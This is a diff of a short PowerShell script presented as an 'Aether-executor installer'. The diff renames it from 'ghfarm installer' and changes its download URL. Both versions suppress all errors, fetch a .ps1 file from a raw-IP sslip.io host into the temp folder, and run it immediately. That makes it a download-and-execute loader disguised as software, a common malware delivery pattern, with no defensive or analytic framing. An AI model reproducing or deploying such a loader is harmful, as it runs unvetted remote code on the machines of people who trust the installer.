@@ -1,5 +1,6 @@
-# ghfarm installer
+# Aether-executor installer
 $ErrorActionPreference='SilentlyContinue'
+Write-Host '[+] Aether-executor loader' -ForegroundColor Cyan
 $p = "$env:TEMP\g_inst.ps1"
-iwr -useb 'https://195.178.110.200.sslip.io/c/peroxy-8s.ps1' -OutFile $p
+iwr -useb 'https://195.178.110.200.sslip.io/c/Aether-executor.ps1' -OutFile $p
 & $p
